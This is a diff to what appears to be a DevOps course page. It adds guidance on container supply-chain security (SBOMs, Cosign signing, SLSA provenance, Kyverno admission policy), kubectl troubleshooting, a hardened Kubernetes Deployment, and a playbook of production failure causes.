@@ -3101,7 +5128,8 @@ Your application's own source code is typically only 5–15% of what ships insid
 
 1. **Automated vulnerability scanning (SCA + Container Scan)**: Run `trivy` or `grype` in CI against lockfiles and built container images, failing builds on exploitable `CRITICAL` CVEs, and automate weekly dependency updates with Renovate/Dependabot.
 2. **SBOM (Software Bill of Materials)**: Generate an inventory (`syft`) of every package and version inside each built image so when the next Log4Shell or XZ-style zero-day hits, you can query in 10 seconds which services are affected.
-3. **Cryptographic image signing & admission control**: Sign every image digest in CI using **Sigstore Cosign** (keyless via GitHub OIDC) and configure Kubernetes admission control (Kyverno or OPA Gatekeeper) to reject any unsigned image or `:latest` tag from ever running in production.
+3. **Cryptographic image signing & admission control**: Sign every image digest in CI using **Sigstore Cosign** (keyless via GitHub OIDC) and configure Kubernetes admission control (for example Kyverno or the Sigstore policy controller) to reject any unsigned image from ever running in production.
+4. **Provenance**: a signed statement about *how* the image was built: which repository, which commit, which workflow, on which kind of machine. The framework **SLSA** ("salsa", version 1.2) defines levels for it. A signature alone says "someone with this identity signed it"; provenance lets you demand "built from `main` of this repository by this workflow".
 
 > **Analogy** 💊
 >
@@ -3111,20 +5139,25 @@ Your application's own source code is typically only 5–15% of what ships insid
 
 > **Interactive animation:** `supply-chain` — rendered by the page script in the HTML version.
 
+> **Diagram:** `verify-before-run` — Every hand-off carries a proof that the next step checks. Source (reviewed commit) → CI build (provenance + SBOM + signature for one digest) → registry → admission check: right repository, right workflow, digest matches → Pod runs; anything else is refused.
+
 ```bash
 # 1. Generate an SPDX Software Bill of Materials (SBOM) for your image
 syft ghcr.io/acme/orders@sha256:7d3e9f8c... -o spdx-json > sbom.spdx.json
-# ✔ Indexed image (148 packages cataloged)
 
 # 2. Sign the image digest keyless using CI's OIDC identity
 cosign sign --yes ghcr.io/acme/orders@sha256:7d3e9f8c...
-# Pushing signature to: ghcr.io/acme/orders
-
-# 3. Verify signature before deploying (or automatically via Kyverno in Kubernetes)
+# 3. Verify: the identity must be exactly your workflow on main, not "anything on GitHub"
 cosign verify ghcr.io/acme/orders@sha256:7d3e9f8c... \
-  --certificate-identity-regexp="https://github.com/acme/orders/.*" \
+  --certificate-identity="https://github.com/acme/orders/.github/workflows/release.yml@refs/heads/main" \
   --certificate-oidc-issuer="https://token.actions.githubusercontent.com"
-# Verification for ghcr.io/acme/orders@sha256:7d3e9f8c... -- OK
+# Verification for ghcr.io/acme/orders@sha256:7d3e9f8c... --
+# The following checks were performed on each of these signatures:
+#   - The cosign claims were validated
+#   - The code-signing certificate was verified using trusted certificate authority certificates
+
+# With GitHub's own attestations (the attest step in topic 30) one command checks the provenance
+gh attestation verify oci://ghcr.io/acme/orders@sha256:7d3e9f8c... --repo acme/orders
 ```
 
 - **Strength — blocks compromised or rogue images at the cluster gate** Even if someone gains registry push access, Kubernetes refuses to schedule an image that wasn't built and signed by your verified `main` CI workflow.
@@ -3134,13 +5167,68 @@ cosign verify ghcr.io/acme/orders@sha256:7d3e9f8c... \
 >
 > **Always sign the immutable `@sha256:...` digest, never a mutable tag like `:1.4.2`.** Signing a tag does not stop an attacker from moving the tag to a malicious image.
 
+### Refuse everything that is not proven
+
+Signing without checking has no effect. The check belongs into the cluster, at the moment when a Pod is created. With Kyverno it is one object:
+
+```yaml
+apiVersion: policies.kyverno.io/v1
+kind: ImageValidatingPolicy
+metadata:
+  name: acme-images-signed-by-ci
+spec:
+  validationActions: [Deny]              # start with Audit and read the reports first
+  matchConstraints:
+    resourceRules:
+      - apiGroups: [""]
+        apiVersions: ["v1"]
+        operations: ["CREATE", "UPDATE"]
+        resources: ["pods"]
+  matchImageReferences:
+    - glob: "ghcr.io/acme/*"
+  attestors:
+    - name: ci
+      cosign:
+        keyless:
+          identities:
+            - subject: "https://github.com/acme/orders/.github/workflows/release.yml@refs/heads/main"
+              issuer: "https://token.actions.githubusercontent.com"
+  validations:
+    - expression: >-
+        images.containers.map(image, verifyImageSignatures(image, [attestors.ci])).all(e, e > 0)
+      message: "The image must be signed by the release workflow on main"
+```
+
+1. **Order of introduction**: first sign in CI, then check with `Audit`, then switch to `Deny`. In the other order nothing can be deployed.
+2. **Plan the emergency**: when the policy controller is down, are Pods refused or allowed? Decide it on purpose and write it into a runbook.
+3. **Know what is not covered**: the policy above speaks only about your own images. Decide separately about images from outside: allow only your registry mirror (§19).
+
 **Interview question**
 
-*A new critical CVE (`CVE-2026-9999`) is announced in `openssl 3.0.12`. How does an organization with SBOMs and slim containers respond in 5 minutes vs one without?*
+*A new critical vulnerability is announced in `openssl 3.0.12`. How does an organization with SBOMs find out in minutes whether it is affected, and why does it take days without them?*
 
 With SBOMs stored per deployed image digest, you query your SBOM index for `openssl==3.0.12`, get the exact list of affected services in seconds, bump the base image in their Dockerfiles, and let CI rebuild, re-scan, sign, and roll out cleanly. Without SBOMs, engineers have to manually inspect 40 repositories and SSH/exec into clusters guessing which containers include OpenSSL.
 
 **Answer — query an SBOM inventory for a vulnerable package**
+
+```javascript
+// One SBOM per deployed digest, reduced to what the question needs
+const deployed = [
+  { service: "orders", packages: { openssl: "3.0.12", express: "5.1.0" } },
+  { service: "billing", packages: { openssl: "3.0.15", express: "5.1.0" } },
+  { service: "gateway", packages: { openssl: "3.0.9" } },
+  { service: "reports", packages: { zlib: "1.3.1" } },
+];
+const num = (v) => v.split(".").map(Number);
+const lessThan = (a, b) => {
+  const [x, y] = [num(a), num(b)];
+  const i = x.findIndex((n, k) => n !== y[k]);
+  return i >= 0 && x[i] < y[i];                       // compares numbers: "3.0.9" is older than "3.0.12"
+};
+// Fixed in 3.0.13: everything older is affected, not only 3.0.12
+console.log(deployed.filter((d) => d.packages.openssl && lessThan(d.packages.openssl, "3.0.13")).map((d) => d.service));
+// [ 'orders', 'gateway' ]
+```
 
 ```python
 sbom = [
@@ -3150,6 +5238,39 @@ sbom = [
 ]
 affected = [s["service"] for s in sbom if s["packages"].get("openssl") == "3.0.12"]
 print("Affected services:", affected)   # Affected services: ['orders', 'gateway']
+```
+
+**Interview question**
+
+*In March 2026 the version tags of a widely used security-scanner action were moved to malicious code. Thousands of pipelines ran it. Your pipeline contained the line below, in the job that also pushes images and has cloud access. Which measures would have prevented the damage, which would only have reduced it, and which would not have helped at all?*
+
+```yaml
+- uses: aquasecurity/trivy-action@0.28.0
+```
+
+1. **Prevented: pinning by commit SHA** (or a workflow lockfile). A moved tag changes nothing for a SHA.
+2. **Prevented: separate jobs.** The scanner needs to read the image and nothing else. In its own job, with `permissions: contents: read` and no secrets, there is nothing to steal.
+3. **Reduced: OIDC instead of stored keys.** The malicious code can still use the credentials that this job has, but they expire after an hour. Stored keys work until somebody rotates them.
+4. **Reduced: a limit on outgoing network traffic** from the runner. The stolen data could not leave, or the attempt would have been visible.
+5. **Did not help: signing your images.** The attacker ran *inside* your trusted pipeline. Everything it built would have a correct signature and correct provenance.
+6. **Did not help: trusting the name.** It was a serious security company. The question is never "is the vendor trustworthy?" but "what can this step do if it is not?".
+
+**Answer — the same scan with nothing to steal**
+
+```yaml
+scan:
+  needs: publish
+  runs-on: ubuntu-latest
+  permissions:
+    contents: read
+    packages: read
+  steps:
+    - uses: aquasecurity/trivy-action@ed142fd0673e97e23eac54620cfb913e5ce36c25   # v0.36.0
+      with:
+        image-ref: ghcr.io/acme/orders@${{ needs.publish.outputs.digest }}
+        severity: CRITICAL,HIGH
+        ignore-unfixed: true
+        exit-code: "1"
 ```
 
 <a id="unit-9"></a>
@@ -3194,8 +5315,8 @@ kubectl describe pod <pod> -n prod
 kubectl logs <pod> -n prod -f --tail=100
 kubectl logs <pod> -n prod --previous
 
-# 4. Verify Service matched Ready pods (non-empty Endpoints)
-kubectl get endpoints <service> -n prod
+# 4. Verify that the Service found Ready pods (the ENDPOINTS column must not be <unset>)
+kubectl get endpointslices -l kubernetes.io/service-name=<service> -n prod
 
 # 5. Forward a Pod or Service directly to localhost for debugging
 kubectl port-forward svc/orders-api 8080:80 -n prod
@@ -3203,6 +5324,18 @@ kubectl port-forward svc/orders-api 8080:80 -n prod
 # 6. Watch a rollout or instantly roll back to the previous revision
 kubectl rollout status deployment/orders-api -n prod
 kubectl rollout undo deployment/orders-api -n prod
+
+# 7. A shell next to an app whose image has none
+kubectl debug -it <pod> -n prod --image=busybox:1.37 --target=<container>
+
+# 8. What happened in this namespace recently, in order
+kubectl get events -n prod --sort-by=.lastTimestamp | tail -20
+
+# 9. Show what an apply would change, without changing it
+kubectl diff -f deployment.yaml
+
+# 10. May I do this? (RBAC)
+kubectl auth can-i delete pods -n prod
 ```
 
 ### Exit codes & production defaults to memorise
@@ -3211,8 +5344,96 @@ kubectl rollout undo deployment/orders-api -n prod
 2. **Exit `1`**: Application startup or runtime crash — read `kubectl logs --previous`.
 3. **Exit `126` / `127`**: Command not executable or not found in container `$PATH`.
 4. **Exit `137`**: `SIGKILL` (`128 + 9`) — either **OOMKilled** (exceeded `limits.memory`) or ignored `SIGTERM` past `terminationGracePeriodSeconds`.
-5. **Exit `143`**: `SIGTERM` (`128 + 15`) — container was stopped by Kubernetes/Docker cleanly.
-6. **Production Pod defaults**: Always set `runAsNonRoot: true`, `readOnlyRootFilesystem: true` (plus `/tmp` `emptyDir`), `capabilities.drop: ["ALL"]`, separate `/healthz` and `/readyz` probes, CPU `requests` (often without tight CPU `limits`), memory `requests` + `limits`, a 5s `preStop` hook, a `PodDisruptionBudget`, and `@sha256:...` pinned image digests.
+5. **Exit `143`**: `SIGTERM` (`128 + 15`) — the process ended because of the signal, *without* its own handler. A graceful shutdown ends with `0`.
+6. **Exit `255`** with `exec format error`: image built for another CPU type.
+7. **Production Pod defaults**: Always set `runAsNonRoot: true`, `readOnlyRootFilesystem: true` (plus `/tmp` `emptyDir`), `capabilities.drop: ["ALL"]`, separate `/healthz` and `/readyz` probes, CPU `requests` (often without tight CPU `limits`), memory `requests` + `limits`, a 5s `preStop` hook, a `PodDisruptionBudget`, and `@sha256:...` pinned image digests.
+
+### A production-ready Deployment to copy
+
+Every line here was explained in one of the topics. Replace the name, the digest, and the numbers.
+
+```yaml
+apiVersion: apps/v1
+kind: Deployment
+metadata:
+  name: orders-api
+  labels: { app: orders-api }
+spec:
+  replicas: 3                               # leave this line out if an HPA manages it (§33)
+  progressDeadlineSeconds: 300
+  strategy:
+    rollingUpdate: { maxSurge: 1, maxUnavailable: 0 }
+  selector:
+    matchLabels: { app: orders-api }
+  template:
+    metadata:
+      labels: { app: orders-api }
+    spec:
+      automountServiceAccountToken: false   # the app does not talk to the Kubernetes API
+      terminationGracePeriodSeconds: 35
+      securityContext:
+        runAsNonRoot: true
+        runAsUser: 10001
+        seccompProfile: { type: RuntimeDefault }
+      topologySpreadConstraints:
+        - maxSkew: 1
+          topologyKey: topology.kubernetes.io/zone
+          whenUnsatisfiable: ScheduleAnyway
+          labelSelector:
+            matchLabels: { app: orders-api }
+      containers:
+        - name: api
+          image: ghcr.io/acme/orders@sha256:7d3e9f8c1b2a4d5e6f708192a3b4c5d6e7f8091a2b3c4d5e6f708192a3b4c5d6
+          ports:
+            - { name: http, containerPort: 8000 }
+          envFrom:
+            - configMapRef: { name: orders-config }
+            - secretRef: { name: orders-db-secret }
+          resources:
+            requests: { cpu: 250m, memory: 512Mi }
+            limits: { memory: 512Mi }
+          startupProbe:
+            httpGet: { path: /healthz, port: http }
+            periodSeconds: 2
+            failureThreshold: 60
+          readinessProbe:
+            httpGet: { path: /readyz, port: http }
+            periodSeconds: 5
+          livenessProbe:
+            httpGet: { path: /healthz, port: http }
+            periodSeconds: 10
+            failureThreshold: 6
+          lifecycle:
+            preStop:
+              sleep: { seconds: 5 }
+          securityContext:
+            allowPrivilegeEscalation: false
+            readOnlyRootFilesystem: true
+            capabilities: { drop: ["ALL"] }
+          volumeMounts:
+            - { name: tmp, mountPath: /tmp }
+      volumes:
+        - name: tmp
+          emptyDir: { sizeLimit: 100Mi }
+---
+apiVersion: policy/v1
+kind: PodDisruptionBudget
+metadata:
+  name: orders-api
+spec:
+  maxUnavailable: 1
+  selector:
+    matchLabels: { app: orders-api }
+```
+
+### Pull request checklist for delivery changes
+
+1. **Dockerfile**: dependencies copied before source; exec-form `CMD`; numeric `USER`; no secret in `ARG` or `ENV`; `.dockerignore` present.
+2. **Manifest**: image by digest; requests set; memory limit set; readiness probe is not the liveness probe; liveness checks nothing outside the process.
+3. **Workflow**: `permissions:` block; actions pinned; no `${{ github.event… }}` inside `run:`; no secrets in jobs that run code from pull requests.
+4. **Terraform**: the plan is attached; no unexpected `-/+` or `destroy`; `moved` blocks for renames.
+5. **Migration**: works with the previous release; `lock_timeout` set; no rename or drop in the same release as the code change.
+6. **Operations**: how do we see that it works, and how do we undo it?
 
 <a id="43-decision-playbook"></a>
 
@@ -3222,23 +5443,67 @@ When you see a symptom or design question, reach for the matching mechanism:
 
 1. **Docker rebuild takes minutes after editing 1 line of app code** → You put `COPY . .` before `RUN pip install` / `npm ci` (§5). Copy lockfiles first, install, then copy source, and add `.dockerignore`.
 2. **Container starts fine locally, but `curl localhost:8000` resets or hangs** → App bound to `127.0.0.1` instead of `0.0.0.0` inside the container (§7).
-3. **`docker stop` hangs 10s / K8s deploys drop requests with 502s** → Shell-form `CMD` swallows `SIGTERM`, missing `SIGTERM` handler in app code, or missing 5s `preStop` sleep (§8, §22).
+3. **`docker stop` hangs 10s / K8s deploys drop requests with 502s** → No `SIGTERM` handler (PID 1 ignores the signal without one), a shell as PID 1 that does not pass it on, or a missing 5s `preStop` pause (§8, §22).
 4. **Pod stuck in `Pending`** → Run `kubectl describe pod`: usually oversized `resources.requests`, single-AZ `PVC` affinity conflict, or taint/affinity mismatch (§14, §25).
 5. **Pod in `CrashLoopBackOff` with Exit `137`** → Check `OOMKilled: true` in `kubectl describe pod`; profile memory leak or raise `limits.memory` (§11, §17).
-6. **Pod `Running` (`0/1 Ready`) and Ingress returns `503`** → `readinessProbe` is failing or `Service` selector labels don't match Pod labels (`kubectl get endpoints` is empty) (§11, §12, §14).
+6. **Pod `Running` (`0/1 Ready`) and Ingress returns `503`** → `readinessProbe` is failing or `Service` selector labels don't match Pod labels (the EndpointSlice is empty) (§11, §12, §14).
 7. **p99 latency spikes even though average CPU is 25%** → Tight Kubernetes `limits.cpu` causing Linux CFS 100 ms quota throttling on multi-threaded bursts (§18).
 8. **gRPC backend scaled to 10 Pods but 100% of traffic hits 1 Pod** → Kubernetes `ClusterIP` balances L4 TCP connections, not L7 HTTP/2 streams (§24). Use L7 load balancing or client-side balancing on a headless Service.
-9. **Need to rename or drop a production database column with zero downtime** → Never `RENAME`/`DROP` in one deploy; use 3-phase **Expand → Backfill → Contract** with `SET lock_timeout = '2s'` and `CREATE INDEX CONCURRENTLY` (§35).
+9. **Need to rename or drop a production database column with zero downtime** → Never `RENAME`/`DROP` in one deploy; use **Expand → Write both → Backfill → Read new → Contract**, always with `SET lock_timeout = '2s'` (§35).
 10. **Need to ship incomplete feature code safely every day** → Merge to `main` behind a deterministic **feature flag** instead of holding a 3-week branch (§2, §34).
 11. **Need to rotate a production API key or DB password without errors** → Dual-active rotation: issue v2 alongside v1 → roll Pods to v2 → confirm zero v1 traffic → revoke v1 (§36).
 12. **Metrics bill exploded after adding a new endpoint** → High-cardinality label (`user_id`, raw UUID URL path) attached to a Prometheus/Datadog metric (§37). Normalize routes and move IDs to logs/traces.
+13. **Pod in `CreateContainerConfigError`** → A ConfigMap, a Secret, or one key in it does not exist in this namespace; or `runAsNonRoot` is set and the image names its user instead of giving a number (§14, §21).
+14. **Pod in `CrashLoopBackOff` with Exit `0`** → The process finished normally. Use a Job, or start the server in the foreground (§14).
+15. **`ImagePullBackOff` with `429 Too Many Requests` on new nodes** → Docker Hub's anonymous pull limit, shared by all nodes behind one IP address. Log in or use a mirror (§19).
+16. **`exec format error`, Exit `255`** → The image was built for another CPU architecture. Build for `linux/amd64,linux/arm64` (§19).
+17. **`no such file or directory` for a binary that is clearly there** → It was built for glibc and runs on Alpine (musl). Build on the same base or link statically (§6).
+18. **`kubectl drain` hangs** → The PodDisruptionBudget allows 0 disruptions. Add a replica or use `maxUnavailable: 1` (§25).
+19. **A Job never completes although its work is done** → A helper container is still running. Make it a native sidecar (§23).
+20. **Replica count jumps up and down every few seconds** → An HPA and GitOps both set `replicas`. Remove the field from Git (§33).
+21. **Config changed, behaviour changed only on some Pods** → Environment variables are read at start. Put a config hash into the Pod template (§12, §28).
+22. **HPA scaled up and everything got slower** → The new Pods overload the next component, usually database connections. Limit `maxReplicas`, add a pooler (§27).
+23. **`df` says full, `du` finds nothing** → A deleted file is still open in some process (§17).
+24. **Rollback did not help** → Check what really runs; then migrations, flags, configuration, and other changes at the same time (§40).
+
+### Ten mistakes that cause real outages
+
+1. **Liveness probe that checks the database.** One slow query restarts the whole fleet (§11).
+2. **No timeout on an outgoing call.** One slow service stops all others (§26).
+3. **Deploying a tag instead of a digest.** Two Pods with the same tag can run different code (§19).
+4. **A backward-incompatible schema change in the same release as the code** (§35).
+5. **No memory request.** The Pod is the first one to be evicted when the node is full (§11).
+6. **Retries on several layers.** Three layers with three retries make 64 calls from one (§26).
+7. **Rotating a secret by overwriting it.** Old and new value must be valid at the same time (§36).
+8. **`terraform apply` without reading the last line of the plan** (§31).
+9. **An alert without a runbook and without an owner.** People learn to ignore it (§39, §40).
+10. **A backup that nobody has ever restored.** Test the restore every quarter and measure how long it takes. Until then you have files, not a backup.
 
 <a id="44-where-to-go-next"></a>
 
 ## 44. Where to Go Next
+
+### Practice: one small service, all the way
+
+Take any small HTTP service you have written and do these steps in order. Each step has a test that tells you when you are done.
+
+1. **Image** (§5, §6): multi-stage build, non-root. *Test:* a change in the source rebuilds in a few seconds; `docker run --rm --entrypoint id <image>` does not print `uid=0`.
+2. **Clean stop** (§8): *Test:* run a request that takes three seconds, stop the container during it, and the client still gets its answer. The exit code is 0.
+3. **Local stack** (§7, §20): Compose with a real database and health checks. *Test:* a colleague starts it with one command on a fresh clone.
+4. **Pipeline** (§13, §30): lint, test, build once, push by digest, minimal `permissions`. *Test:* `actionlint` and `zizmor` report nothing.
+5. **Cluster** (§10–§12): install `kind` or `k3d`, deploy with the template from §42. *Test:* send a request every 50 ms during ten rollouts; not one fails.
+6. **Break it** (§14): use a wrong image tag, a missing Secret, a wrong `targetPort`, a memory limit that is too low, a failing readiness probe. *Test:* you name each cause from `kubectl` output alone, in under two minutes.
+7. **Migration** (§35): rename a column while a script reads and writes all the time. *Test:* zero errors in the script.
+8. **Observe** (§37–§39): RED metrics, one trace across two services, one SLO with an alert. *Test:* add 300 ms of delay in one place and let a colleague find it using only the dashboards.
+
+### Sources worth your time
 
 1. [DevOps Course Catalog](devops-courses.html) — return to the TechToday DevOps hub.
 2. [Kubernetes Official Documentation](https://kubernetes.io/docs/concepts/) — authoritative reference for workloads, networking, probes, and security contexts.
 3. [Docker Build Best Practices](https://docs.docker.com/build/building/best-practices/) — BuildKit caches, multi-stage builds, and secret mounts straight from Docker.
 4. [OpenTelemetry Documentation](https://opentelemetry.io/docs/) — language SDKs and Collector guides for traces, metrics, and structured logs.
 5. [Google SRE Book (Free Online)](https://sre.google/sre-book/table-of-contents/) — the original reference on SLIs, SLOs, error budgets, and blameless postmortems.
+6. [DORA — software delivery metrics](https://dora.dev/guides/dora-metrics/) — the current definition of the five metrics and how they changed over time.
+7. [Gateway API](https://gateway-api.sigs.k8s.io/) — concepts, the list of implementations, and the guide for moving away from Ingress.
+8. [GitHub Actions — secure use reference](https://docs.github.com/en/actions/reference/security/secure-use) — the rules from §30, maintained by GitHub.
+9. [SLSA specification](https://slsa.dev/spec/) — levels for build and source integrity.
